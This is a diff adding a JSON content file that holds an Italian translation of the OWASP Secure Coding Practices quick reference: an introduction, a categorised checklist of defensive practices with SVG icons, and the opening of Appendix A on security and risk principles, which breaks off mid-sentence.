@@ -1,0 +1,1486 @@
+{
+ "meta": {
+  "pageTitle": "Guida rapida alla codifica sicura",
+  "title": "Pratiche di codifica sicura",
+  "subtitle": "Guida di riferimento rapido",
+  "quote": {
+   "text": "In genere, costruire software sicuro è molto meno costoso che correggere i problemi di sicurezza dopo il completamento del pacchetto software, senza contare i costi che possono derivare da una violazione della sicurezza.",
+   "emphasis": "molto meno costoso",
+   "author": "OWASP Secure Coding Practices",
+   "source": ""
+  },
+  "kicker": "OWASP"
+ },
+ "intro": {
+  "id": "introduction",
+  "title": "Introduzione",
+  "html": "<p>Questo documento, indipendente dalla tecnologia, definisce un insieme di pratiche generali di codifica sicura del software, in formato checklist, che possono essere integrate nel ciclo di vita dello sviluppo software. L'implementazione di queste pratiche mitigherà la maggior parte delle vulnerabilità software più comuni.</p> <p><span class=\"hl\">In genere, costruire software sicuro è molto meno costoso che correggere i problemi di sicurezza dopo il completamento del pacchetto software, senza contare i costi che possono derivare da una violazione della sicurezza.</span></p> <p>Proteggere le risorse software critiche è più importante che mai, poiché l'attenzione degli attaccanti si è spostata progressivamente verso il livello applicativo. Uno studio SANS del 2009 ha rilevato che gli attacchi contro le applicazioni web rappresentano oltre il 60% del totale dei tentativi di attacco osservati su Internet.</p> <p>Nell'utilizzare questa guida, i team di sviluppo dovrebbero iniziare valutando la maturità del proprio ciclo di vita di sviluppo software sicuro e il livello di conoscenza del proprio personale di sviluppo. Poiché questa guida non copre i dettagli di come implementare ciascuna pratica di codifica, gli sviluppatori dovranno avere già le conoscenze necessarie oppure disporre di risorse sufficienti che forniscano le indicazioni richieste. Questa guida fornisce pratiche di codifica che possono essere tradotte in requisiti di codifica senza che lo sviluppatore debba avere una conoscenza approfondita delle vulnerabilità di sicurezza e degli exploit. Tuttavia, altri membri del team di sviluppo dovrebbero avere la responsabilità, la formazione adeguata, gli strumenti e le risorse per verificare che la progettazione e l'implementazione dell'intero sistema siano sicure.</p> </li> </ul>"
+ },
+ "checklist": {
+  "id": "checklist",
+  "title": "Checklist delle pratiche di codifica sicura",
+  "categories": [
+   {
+    "id": "input-validation",
+    "title": "Validazione dell'input",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M3 4h18l-7 8.5V19l-4 2v-8.5z\"/></svg>",
+    "items": [
+     "Eseguire tutta la validazione dell'input su un sistema attendibile (lato server, non lato client)",
+     "Identificare tutte le fonti di dati e classificarle in attendibili e non attendibili",
+     "Validare tutti i dati provenienti da fonti non attendibili (database, flussi di file, ecc.)",
+     "Usare una routine di validazione dell'input centralizzata per l'intera applicazione",
+     "Specificare i set di caratteri, come UTF-8, per tutte le fonti di input (canonicalizzazione)",
+     "Codificare l'input in un set di caratteri comune prima di validarlo",
+     "Tutti i fallimenti di validazione dovrebbero comportare il rifiuto dell'input",
+     "Se il sistema supporta i set di caratteri estesi UTF-8, validare dopo il completamento della decodifica UTF-8",
+     "Validare tutti i dati forniti dal client prima di elaborarli",
+     "Verificare che i valori degli header del protocollo, sia nelle richieste sia nelle risposte, contengano solo caratteri ASCII",
+     "Validare i dati provenienti dai redirect",
+     "Validare i tipi di dati attesi usando una allow list anziché una deny list",
+     "Validare l'intervallo dei dati",
+     "Validare la lunghezza dei dati",
+     "Se è necessario consentire input potenzialmente pericoloso, implementare controlli aggiuntivi",
+     "Se la routine di validazione standard non è in grado di gestire alcuni input, usare controlli distinti aggiuntivi",
+     "Utilizzare la canonicalizzazione per contrastare gli attacchi di offuscamento"
+    ]
+   },
+   {
+    "id": "output-encoding",
+    "title": "Codifica dell'output",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M8 7l-5 5 5 5M16 7l5 5-5 5M14 4l-4 16\"/></svg>",
+    "items": [
+     "Eseguire tutta la codifica dell'output su un sistema attendibile (lato server, non lato client)",
+     "Utilizzare una routine standard e collaudata per ogni tipo di codifica in uscita",
+     "Specificare i set di caratteri, come UTF-8, per tutti gli output",
+     "Applicare la codifica contestuale dell'output a tutti i dati provenienti da fonti non attendibili restituiti al client",
+     "Assicurarsi che la codifica dell'output sia sicura per tutti i sistemi di destinazione",
+     "Sanificare in modo contestuale tutto l'output di dati non attendibili verso query SQL, XML e LDAP",
+     "Sanificare tutto l'output di dati non attendibili verso comandi del sistema operativo"
+    ]
+   },
+   {
+    "id": "authentication-and-password-management",
+    "title": "Autenticazione e gestione delle password",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"8\" cy=\"15\" r=\"4\"/><path d=\"M11 12l9-9M16 7l3 3M14 9l2 2\"/></svg>",
+    "items": [
+     "Richiedere l'autenticazione per tutte le pagine e le risorse, ad eccezione di quelle specificamente destinate a essere pubbliche",
+     "Tutti i controlli di autenticazione devono essere applicati su un sistema attendibile",
+     "Stabilire e utilizzare, ove possibile, servizi di autenticazione standard e collaudati",
+     "Usare un'implementazione centralizzata per tutti i controlli di autenticazione, comprese le librerie che richiamano servizi di autenticazione esterni",
+     "Separare la logica di autenticazione dalla risorsa richiesta e usare il reindirizzamento da e verso il controllo di autenticazione centralizzato",
+     "Tutti i controlli di autenticazione dovrebbero fallire in modo sicuro",
+     "Tutte le funzioni amministrative e di gestione degli account devono essere sicure almeno quanto il meccanismo di autenticazione principale",
+     "Se l'applicazione gestisce un archivio di credenziali, usare hash con salt a senso unico crittograficamente robusti",
+     "L'hashing delle password deve essere implementato su un sistema attendibile (lato server, non lato client)",
+     "Validare i dati di autenticazione solo al completamento dell'inserimento di tutti i dati",
+     "Le risposte a un'autenticazione non riuscita non dovrebbero indicare quale parte dei dati di autenticazione fosse errata",
+     "Utilizzare l'autenticazione per le connessioni a sistemi esterni che coinvolgono informazioni o funzioni sensibili",
+     "Le credenziali di autenticazione per accedere a servizi esterni all'applicazione dovrebbero essere conservate in un archivio sicuro",
+     "Usare solo richieste HTTP POST per trasmettere le credenziali di autenticazione",
+     "Inviare le password non temporanee solo su una connessione cifrata o come dati cifrati",
+     "Imporre i requisiti di complessità delle password stabiliti da policy o normative",
+     "Imporre i requisiti di lunghezza delle password stabiliti da policy o normative",
+     "L'inserimento della password dovrebbe essere oscurato sullo schermo dell'utente",
+     "Imporre la disabilitazione dell'account dopo un numero stabilito di tentativi di accesso non validi",
+     "Le operazioni di reimpostazione e modifica della password richiedono lo stesso livello di controlli della creazione dell'account e dell'autenticazione",
+     "Le domande per la reimpostazione della password dovrebbero supportare risposte sufficientemente casuali",
+     "Se si usa la reimpostazione tramite email, inviare l'email solo a un indirizzo preregistrato con un link/password temporaneo",
+     "Le password e i link temporanei dovrebbero avere una breve scadenza",
+     "Imporre la modifica delle password temporanee al primo utilizzo successivo",
+     "Notificare agli utenti l'avvenuta reimpostazione della password",
+     "Impedire il riutilizzo delle password",
+     "Le password dovrebbero avere almeno un giorno di anzianità prima di poter essere modificate, per prevenire attacchi basati sul riutilizzo delle password",
+     "Imporre la modifica delle password in base ai requisiti stabiliti da policy o normative, con l'intervallo tra le reimpostazioni controllato a livello amministrativo",
+     "Disabilitare la funzionalità \"ricordami\" per i campi password",
+     "L'ultimo utilizzo (riuscito o non riuscito) di un account utente dovrebbe essere comunicato all'utente al successivo accesso riuscito",
+     "Implementare un monitoraggio per individuare attacchi contro più account utente che utilizzano la stessa password",
+     "Modificare tutte le password e gli ID utente predefiniti forniti dal produttore oppure disabilitare gli account associati",
+     "Riautenticare gli utenti prima di eseguire operazioni critiche",
+     "Usare l'autenticazione a più fattori (MFA) per gli account altamente sensibili o con transazioni di alto valore",
+     "Se si usa codice di terze parti per l'autenticazione, ispezionarlo attentamente per assicurarsi che non sia affetto da codice malevolo"
+    ]
+   },
+   {
+    "id": "session-management",
+    "title": "Gestione delle sessioni",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"12\" cy=\"12\" r=\"9\"/><path d=\"M12 7v5l3 2\"/></svg>",
+    "items": [
+     "Utilizzare i controlli di gestione delle sessioni del server o del framework. L'applicazione deve riconoscere come validi solo questi identificativi di sessione",
+     "La creazione dell'identificativo di sessione deve sempre avvenire su un sistema attendibile (lato server, non lato client)",
+     "I controlli di gestione delle sessioni dovrebbero utilizzare algoritmi ben verificati che garantiscano identificativi di sessione sufficientemente casuali",
+     "Impostare dominio e percorso dei cookie contenenti identificativi di sessione autenticati su un valore opportunamente ristretto per il sito",
+     "La funzionalità di logout dovrebbe terminare completamente la sessione o la connessione associata",
+     "La funzionalità di logout dovrebbe essere disponibile da tutte le pagine protette da autorizzazione",
+     "Stabilire un timeout di inattività della sessione il più breve possibile, bilanciando il rischio con i requisiti funzionali di business",
+     "Non consentire accessi persistenti e imporre la terminazione periodica delle sessioni, anche quando la sessione è attiva",
+     "Se una sessione è stata stabilita prima del login, chiuderla e stabilire una nuova sessione dopo un login riuscito",
+     "Generare un nuovo identificativo di sessione a ogni riautenticazione",
+     "Non consentire accessi simultanei con lo stesso ID utente",
+     "Non esporre gli identificativi di sessione negli URL, nei messaggi di errore o nei log",
+     "Implementare controlli degli accessi appropriati per proteggere i dati di sessione lato server dall'accesso non autorizzato da parte di altri utenti del server",
+     "Generare periodicamente un nuovo identificativo di sessione e disattivare quello precedente",
+     "Generare un nuovo identificativo di sessione se la sicurezza della connessione passa da HTTP a HTTPS, come può accadere durante l'autenticazione",
+     "Utilizzare in modo coerente HTTPS anziché passare da HTTP a HTTPS",
+     "Integrare la gestione standard delle sessioni per le operazioni lato server sensibili, come la gestione degli account, utilizzando token o parametri casuali robusti per singola sessione",
+     "Integrare la gestione standard delle sessioni per le operazioni altamente sensibili o critiche utilizzando token o parametri casuali robusti per singola richiesta, anziché per singola sessione",
+     "Impostare l'attributo \"secure\" per i cookie trasmessi su una connessione TLS",
+     "Impostare i cookie con l'attributo HttpOnly, a meno che non sia specificamente necessario che script lato client nell'applicazione leggano o impostino il valore di un cookie"
+    ]
+   },
+   {
+    "id": "access-control",
+    "title": "Controllo degli accessi",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"9\" cy=\"8\" r=\"4\"/><path d=\"M2 21c0-4 3-6 7-6s7 2 7 6M17 11l2 2 4-4\"/></svg>",
+    "items": [
+     "Utilizzare solo oggetti di sistema attendibili, ad es. oggetti di sessione lato server, per prendere decisioni di autorizzazione degli accessi",
+     "Utilizzare un unico componente a livello di sito per verificare l'autorizzazione degli accessi. Ciò include le librerie che richiamano servizi di autorizzazione esterni",
+     "I controlli degli accessi dovrebbero fallire in modo sicuro",
+     "Negare ogni accesso se l'applicazione non riesce ad accedere alle proprie informazioni di configurazione della sicurezza",
+     "Applicare i controlli di autorizzazione a ogni richiesta, comprese quelle effettuate da script lato server",
+     "Separare la logica privilegiata dal resto del codice dell'applicazione",
+     "Limitare l'accesso a file o altre risorse, comprese quelle al di fuori del controllo diretto dell'applicazione, ai soli utenti autorizzati",
+     "Limitare l'accesso agli URL protetti ai soli utenti autorizzati",
+     "Limitare l'accesso alle funzioni protette ai soli utenti autorizzati",
+     "Limitare i riferimenti diretti a oggetti ai soli utenti autorizzati",
+     "Limitare l'accesso ai servizi ai soli utenti autorizzati",
+     "Limitare l'accesso ai dati dell'applicazione ai soli utenti autorizzati",
+     "Limitare l'accesso agli attributi di utenti e dati e alle informazioni sulle policy utilizzati dai controlli degli accessi",
+     "Limitare l'accesso alle informazioni di configurazione rilevanti per la sicurezza ai soli utenti autorizzati",
+     "L'implementazione lato server e le rappresentazioni a livello di presentazione delle regole di controllo degli accessi devono coincidere",
+     "Se i dati di stato devono essere memorizzati sul client, utilizzare la cifratura e il controllo di integrità lato server per rilevare manomissioni dello stato",
+     "Imporre che i flussi della logica applicativa rispettino le regole di business",
+     "Limitare il numero di transazioni che un singolo utente o dispositivo può eseguire in un dato periodo di tempo, a un valore abbastanza basso da scoraggiare gli attacchi automatizzati ma superiore al requisito di business effettivo",
+     "Utilizzare l'header \"referer\" solo come controllo supplementare: non dovrebbe mai essere l'unico controllo di autorizzazione, poiché può essere falsificato",
+     "Se sono consentite sessioni autenticate di lunga durata, riconvalidare periodicamente l'autorizzazione dell'utente per assicurarsi che i suoi privilegi non siano cambiati e, in caso contrario, disconnettere l'utente e imporre la riautenticazione",
+     "Implementare l'auditing degli account e imporre la disabilitazione degli account inutilizzati",
+     "L'applicazione deve supportare la disabilitazione degli account e la terminazione delle sessioni quando l'autorizzazione cessa",
+     "Gli account di servizio o gli account che supportano connessioni da o verso sistemi esterni dovrebbero avere il privilegio minimo possibile",
+     "Creare una Access Control Policy per documentare le regole di business, i tipi di dati e i criteri e/o i processi di autorizzazione degli accessi di un'applicazione, in modo che l'accesso possa essere correttamente assegnato e controllato. Ciò include l'identificazione dei requisiti di accesso sia per i dati sia per le risorse di sistema"
+    ]
+   },
+   {
+    "id": "cryptographic-practices",
+    "title": "Pratiche crittografiche",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"4\" y=\"11\" width=\"16\" height=\"10\" rx=\"2\"/><path d=\"M8 11V7a4 4 0 018 0v4\"/></svg>",
+    "items": [
+     "Tutte le funzioni crittografiche utilizzate per proteggere i segreti dall'utente dell'applicazione devono essere implementate su un sistema attendibile",
+     "Proteggere i segreti dall'accesso non autorizzato",
+     "I moduli crittografici dovrebbero fallire in modo sicuro",
+     "Tutti i numeri casuali, i nomi di file casuali, i GUID casuali e le stringhe casuali dovrebbero essere generati utilizzando il generatore di numeri casuali approvato del modulo crittografico",
+     "I moduli crittografici utilizzati dall'applicazione dovrebbero essere conformi a FIPS 140-2 o a uno standard equivalente",
+     "Stabilire e utilizzare una policy e un processo per la gestione delle chiavi crittografiche"
+    ]
+   },
+   {
+    "id": "error-handling-and-logging",
+    "title": "Gestione degli errori e registrazione (log)",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M6 3h8l5 5v13H6z\"/><path d=\"M14 3v5h5M9 13h7M9 17h7\"/></svg>",
+    "items": [
+     "Non divulgare informazioni sensibili nelle risposte di errore, compresi dettagli di sistema, identificativi di sessione o informazioni sugli account",
+     "Utilizzare gestori di errori che non mostrino informazioni di debug o stack trace",
+     "Implementare messaggi di errore generici e utilizzare pagine di errore personalizzate",
+     "L'applicazione dovrebbe gestire gli errori applicativi e non fare affidamento sulla configurazione del server",
+     "Liberare correttamente la memoria allocata quando si verificano condizioni di errore",
+     "La logica di gestione degli errori associata ai controlli di sicurezza dovrebbe negare l'accesso per impostazione predefinita",
+     "Tutti i controlli di registrazione (log) dovrebbero essere implementati su un sistema attendibile",
+     "I controlli di registrazione (log) dovrebbero supportare sia il successo sia il fallimento degli eventi di sicurezza specificati",
+     "Assicurarsi che i log contengano dati degli eventi di log importanti",
+     "Assicurarsi che le voci di log che includono dati non attendibili non vengano eseguite come codice nell'interfaccia o nel software previsto per la visualizzazione dei log",
+     "Limitare l'accesso ai log ai soli individui autorizzati",
+     "Utilizzare una routine centralizzata per tutte le operazioni di registrazione (log)",
+     "Non memorizzare informazioni sensibili nei log, compresi dettagli di sistema non necessari, identificativi di sessione o password",
+     "Assicurarsi che esista un meccanismo per eseguire l'analisi dei log",
+     "Registrare nei log tutti i fallimenti della validazione dell'input",
+     "Registrare nei log tutti i tentativi di autenticazione, in particolare i fallimenti",
+     "Registrare nei log tutti i fallimenti del controllo degli accessi",
+     "Registrare nei log tutti gli eventi di apparente manomissione, comprese le modifiche impreviste ai dati di stato",
+     "Registrare nei log i tentativi di connessione con token di sessione non validi o scaduti",
+     "Registrare nei log tutte le eccezioni di sistema",
+     "Registrare nei log tutte le funzioni amministrative, comprese le modifiche alle impostazioni di configurazione della sicurezza",
+     "Registrare nei log tutti i fallimenti delle connessioni TLS di backend",
+     "Registrare nei log i fallimenti dei moduli crittografici",
+     "Utilizzare una funzione di hash crittografica per convalidare l'integrità delle voci di log"
+    ]
+   },
+   {
+    "id": "data-protection",
+    "title": "Protezione dei dati",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M12 3l8 3v6c0 5-3.5 8-8 9-4.5-1-8-4-8-9V6z\"/><path d=\"M9 12l2 2 4-4\"/></svg>",
+    "items": [
+     "Implementare il privilegio minimo, limitando gli utenti alle sole funzionalità, ai soli dati e alle sole informazioni di sistema necessari per svolgere i propri compiti",
+     "Proteggere dall'accesso non autorizzato tutte le copie in cache o temporanee di dati sensibili memorizzate sul server ed eliminare tali file di lavoro temporanei non appena non sono più necessari.",
+     "Cifrare le informazioni memorizzate altamente sensibili, come i dati di verifica dell'autenticazione, anche se lato server",
+     "Proteggere il codice sorgente lato server dal download da parte di un utente",
+     "Non memorizzare password, stringhe di connessione o altre informazioni sensibili in chiaro o in qualsiasi forma non crittograficamente sicura sul lato client",
+     "Rimuovere i commenti nel codice di produzione accessibile all'utente che possono rivelare informazioni sul sistema backend o altre informazioni sensibili",
+     "Rimuovere la documentazione non necessaria dell'applicazione e del sistema, poiché può rivelare informazioni utili agli attaccanti",
+     "Non includere informazioni sensibili nei parametri delle richieste HTTP GET",
+     "Disabilitare le funzionalità di completamento automatico nei moduli che dovrebbero contenere informazioni sensibili, compresa l'autenticazione",
+     "Disabilitare la cache lato client nelle pagine contenenti informazioni sensibili",
+     "L'applicazione dovrebbe supportare la rimozione dei dati sensibili quando tali dati non sono più necessari",
+     "Implementare controlli degli accessi appropriati per i dati sensibili memorizzati sul server. Ciò include i dati in cache, i file temporanei e i dati che dovrebbero essere accessibili solo a specifici utenti del sistema"
+    ]
+   },
+   {
+    "id": "communication-security",
+    "title": "Sicurezza delle comunicazioni",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M2 9a15 15 0 0120 0M5 12.5a10 10 0 0114 0M8.5 16a5 5 0 017 0\"/><circle cx=\"12\" cy=\"19.5\" r=\".8\"/></svg>",
+    "items": [
+     "Implementare la cifratura per la trasmissione di tutte le informazioni sensibili. Ciò dovrebbe includere TLS per proteggere la connessione e può essere integrato dalla cifratura distinta di file sensibili o di connessioni non basate su HTTP",
+     "I certificati TLS dovrebbero essere validi e avere il nome di dominio corretto, non essere scaduti ed essere installati insieme ai certificati intermedi quando necessario",
+     "Le connessioni TLS fallite non dovrebbero ripiegare su una connessione non sicura",
+     "Utilizzare connessioni TLS per tutti i contenuti che richiedono un accesso autenticato e per tutte le altre informazioni sensibili",
+     "Utilizzare TLS per le connessioni a sistemi esterni che coinvolgono informazioni o funzioni sensibili",
+     "Utilizzare una singola implementazione TLS standard configurata in modo appropriato",
+     "Specificare le codifiche dei caratteri per tutte le connessioni",
+     "Filtrare i parametri contenenti informazioni sensibili dal referer HTTP quando si effettuano collegamenti a siti esterni"
+    ]
+   },
+   {
+    "id": "system-configuration",
+    "title": "Configurazione del sistema",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M4 6h10M18 6h2M4 12h4M12 12h8M4 18h12M20 18h0\"/><circle cx=\"16\" cy=\"6\" r=\"2\"/><circle cx=\"10\" cy=\"12\" r=\"2\"/><circle cx=\"18\" cy=\"18\" r=\"2\"/></svg>",
+    "items": [
+     "Assicurarsi che server, framework e componenti di sistema eseguano l'ultima versione approvata",
+     "Assicurarsi che server, framework e componenti di sistema abbiano tutte le patch rilasciate per la versione in uso",
+     "Disattivare l'elenco delle directory",
+     "Limitare gli account di servizio, di processo e del web server al privilegio minimo possibile",
+     "Quando si verificano eccezioni, fallire in modo sicuro",
+     "Rimuovere tutte le funzionalità e i file non necessari",
+     "Rimuovere il codice di test o qualsiasi funzionalità non destinata alla produzione, prima del rilascio",
+     "Prevenire la divulgazione della struttura delle directory nel file robots.txt inserendo le directory non destinate all'indicizzazione pubblica in una directory padre isolata",
+     "Definire quali metodi HTTP, Get o Post, l'applicazione supporterà e se verranno gestiti in modo diverso nelle varie pagine dell'applicazione",
+     "Disattivare i metodi HTTP non necessari",
+     "Se il web server gestisce versioni diverse di HTTP, assicurarsi che siano configurate in modo analogo e che eventuali differenze siano comprese",
+     "Rimuovere dalle intestazioni di risposta HTTP le informazioni non necessarie relative al sistema operativo, alla versione del web server e ai framework dell'applicazione",
+     "L'archivio della configurazione di sicurezza dell'applicazione dovrebbe poter essere esportato in forma leggibile per supportare l'audit",
+     "Implementare un sistema di gestione degli asset e registrarvi i componenti di sistema e il software",
+     "Isolare gli ambienti di sviluppo dalla rete di produzione e fornire l'accesso solo ai gruppi di sviluppo e di test autorizzati",
+     "Implementare un sistema di controllo delle modifiche del software per gestire e registrare le modifiche al codice sia in sviluppo sia in produzione"
+    ]
+   },
+   {
+    "id": "database-security",
+    "title": "Sicurezza del database",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><ellipse cx=\"12\" cy=\"5\" rx=\"8\" ry=\"3\"/><path d=\"M4 5v14c0 1.7 3.6 3 8 3s8-1.3 8-3V5M4 12c0 1.7 3.6 3 8 3s8-1.3 8-3\"/></svg>",
+    "items": [
+     "Utilizzare query parametrizzate fortemente tipizzate",
+     "Utilizzare la validazione dell'input e la codifica dell'output e assicurarsi di gestire i metacaratteri. Se questi falliscono, non eseguire il comando del database",
+     "Assicurarsi che le variabili siano fortemente tipizzate",
+     "L'applicazione dovrebbe utilizzare il livello di privilegio più basso possibile quando accede al database",
+     "Utilizzare credenziali sicure per l'accesso al database",
+     "Le stringhe di connessione non dovrebbero essere codificate in modo fisso (hard coded) nell'applicazione. Le stringhe di connessione dovrebbero essere memorizzate in un file di configurazione separato su un sistema attendibile e dovrebbero essere cifrate.",
+     "Utilizzare stored procedure per astrarre l'accesso ai dati e consentire la rimozione dei permessi sulle tabelle di base del database",
+     "Chiudere la connessione il prima possibile",
+     "Rimuovere o modificare tutte le password predefinite di amministrazione del database",
+     "Disattivare tutte le funzionalità non necessarie del database",
+     "Rimuovere i contenuti predefiniti del fornitore non necessari (ad esempio gli schemi di esempio)",
+     "Disabilitare tutti gli account predefiniti non necessari a supportare i requisiti di business",
+     "L'applicazione dovrebbe connettersi al database con credenziali diverse per ogni distinzione di livello di attendibilità (ad esempio utente, utente in sola lettura, ospite, amministratori)"
+    ]
+   },
+   {
+    "id": "file-management",
+    "title": "Gestione dei file",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M3 6a2 2 0 012-2h4l2 3h8a2 2 0 012 2v9a2 2 0 01-2 2H5a2 2 0 01-2-2z\"/></svg>",
+    "items": [
+     "Non passare dati forniti dall'utente direttamente a nessuna funzione di inclusione dinamica",
+     "Richiedere l'autenticazione prima di consentire il caricamento di un file",
+     "Limitare il tipo di file che possono essere caricati ai soli tipi necessari per scopi di business",
+     "Validare che i file caricati siano del tipo previsto controllando le intestazioni del file anziché l'estensione",
+     "Non salvare i file nello stesso contesto web dell'applicazione",
+     "Impedire o limitare il caricamento di qualsiasi file che possa essere interpretato dal web server.",
+     "Disattivare i privilegi di esecuzione sulle directory di caricamento dei file",
+     "Implementare il caricamento sicuro in UNIX montando la directory dei file di destinazione come unità logica usando il percorso associato oppure l'ambiente chroot",
+     "Quando si fa riferimento a file esistenti, utilizzare una allow list di nomi e tipi di file consentiti",
+     "Non passare dati forniti dall'utente a un reindirizzamento dinamico",
+     "Non passare percorsi di directory o di file, ma utilizzare valori di indice associati a un elenco predefinito di percorsi",
+     "Non inviare mai il percorso assoluto del file al client",
+     "Assicurarsi che i file e le risorse dell'applicazione siano di sola lettura",
+     "Analizzare i file caricati dagli utenti alla ricerca di virus e malware"
+    ]
+   },
+   {
+    "id": "memory-management",
+    "title": "Gestione della memoria",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"6\" y=\"6\" width=\"12\" height=\"12\" rx=\"2\"/><rect x=\"9.5\" y=\"9.5\" width=\"5\" height=\"5\"/><path d=\"M9 2v4M15 2v4M9 18v4M15 18v4M2 9h4M2 15h4M18 9h4M18 15h4\"/></svg>",
+    "items": [
+     "Utilizzare controlli di input e di output per i dati non attendibili",
+     "Verificare che il buffer abbia la dimensione specificata",
+     "Quando si utilizzano funzioni che accettano un numero di byte, assicurarsi che la NULL termination sia gestita correttamente",
+     "Verificare i limiti del buffer se la funzione viene chiamata in un ciclo e proteggere dall'overflow",
+     "Troncare tutte le stringhe di input a una lunghezza ragionevole prima di passarle ad altre funzioni",
+     "Chiudere esplicitamente le risorse, senza affidarsi alla garbage collection",
+     "Utilizzare stack non eseguibili quando disponibili",
+     "Evitare l'uso di funzioni note come vulnerabili",
+     "Liberare correttamente la memoria allocata al termine delle funzioni e in tutti i punti di uscita",
+     "Sovrascrivere qualsiasi informazione sensibile memorizzata nella memoria allocata in tutti i punti di uscita dalla funzione"
+    ]
+   },
+   {
+    "id": "general-coding-practices",
+    "title": "Pratiche generali di codifica",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"2\"/><path d=\"M7 10l3 2-3 2M13 15h4\"/></svg>",
+    "items": [
+     "Utilizzare codice gestito testato e approvato anziché creare nuovo codice non gestito per attività comuni",
+     "Utilizzare API integrate specifiche per le attività per eseguire operazioni del sistema operativo. Non consentire all'applicazione di impartire comandi direttamente al sistema operativo, in particolare tramite l'uso di shell dei comandi avviate dall'applicazione",
+     "Utilizzare checksum o hash per verificare l'integrità del codice interpretato, delle librerie, degli eseguibili e dei file di configurazione",
+     "Utilizzare il locking per impedire più richieste simultanee oppure un meccanismo di sincronizzazione per prevenire le race condition",
+     "Proteggere le variabili e le risorse condivise da accessi concorrenti inappropriati",
+     "Inizializzare esplicitamente tutte le variabili e gli altri archivi di dati, durante la dichiarazione o subito prima del primo utilizzo",
+     "Nei casi in cui l'applicazione debba essere eseguita con privilegi elevati, acquisire i privilegi il più tardi possibile e rilasciarli il prima possibile",
+     "Evitare errori di calcolo comprendendo la rappresentazione sottostante del proprio linguaggio di programmazione",
+     "Non passare dati forniti dall'utente a nessuna funzione di esecuzione dinamica",
+     "Impedire agli utenti di generare nuovo codice o di alterare il codice esistente",
+     "Esaminare tutte le applicazioni secondarie, il codice di terze parti e le librerie per determinarne la necessità di business e validarne il funzionamento sicuro",
+     "Implementare aggiornamenti sicuri utilizzando canali cifrati"
+    ]
+   }
+  ]
+ },
+ "appendices": [
+  {
+   "id": "appendix-a",
+   "letter": "A",
+   "nav": "Panoramica",
+   "title": "Appendice A: Principi di sicurezza del software e di rischio",
+   "kind": "html",
+   "html": "<p>La creazione di software sicuro richiede una comprensione di base dei principi di sicurezza. Anche se una revisione completa dei principi di sicurezza va oltre lo scopo di questa guida, ne viene fornita una rapida panoramica.</p> <p>L'obiettivo della sicurezza del software è mantenere la riservatezza, l'integrità e la disponibilità delle risorse informative al fine di consentire il corretto svolgimento delle attività aziendali. Questo obiettivo si raggiunge attraverso l'implementazione di controlli di sicurezza. Questa guida si concentra sui controlli tecnici specifici per mitigare il verificarsi delle vulnerabilità software più comuni. Pur essendo incentrata principalmente sulle applicazioni web e sulla relativa infrastruttura di supporto, la maggior parte delle indicazioni può essere applicata a qualsiasi piattaforma di distribuzione software.</p> <p>È utile comprendere cosa si intenda per rischio, per proteggere l'azienda dai rischi inaccettabili legati alla sua dipendenza dal software. Il rischio è una combinazione di fattori che minacciano il successo dell'azienda. Concettualmente può essere descritto così: un agente di minaccia interagisce con un sistema, che può presentare una vulnerabilità sfruttabile per causare un impatto. Anche se può sembrare un concetto astratto, si pensi a questo esempio: un ladro d'auto (agente di minaccia) percorre un parcheggio controllando le automobili (il sistema) alla ricerca di portiere non chiuse (la vulnerabilità) e, quando ne trova una, apre la portiera (l'exploit) e prende tutto ciò che c'è all'interno (l'impatto). Tutti questi fattori hanno un ruolo nello sviluppo di software sicuro.</p> <p>Esiste una differenza fondamentale tra l'approccio di un team di sviluppo e quello di chi attacca un'applicazione. Un team di sviluppo in genere affronta un'applicazione in base a ciò che deve fare. In altre parole, progetta un'applicazione per svolgere compiti specifici sulla base di requisiti funzionali e casi d'uso documentati. Un attaccante, invece, è più interessato a ciò che si può costringere 